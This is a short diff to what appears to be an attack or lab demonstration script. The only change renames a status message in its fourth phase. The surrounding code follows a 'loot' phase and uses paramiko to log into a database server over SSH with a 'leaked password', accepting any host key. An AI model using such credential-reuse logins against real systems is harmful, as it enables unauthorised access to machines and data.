@@ -100,7 +100,7 @@ def phase_loot(s):
 
 
 def phase_ssh(creds):
-    say(f"\n[4] SSH into ops-db-01 with the leaked password", "b")
+    say(f"\n[4] SSH into the database server with the leaked password", "b")
     c = paramiko.SSHClient()
     c.set_missing_host_key_policy(paramiko.AutoAddPolicy())
     c.connect(T, SSH_PORT, creds[0], creds[1], look_for_keys=False, allow_agent=False, timeout=10)
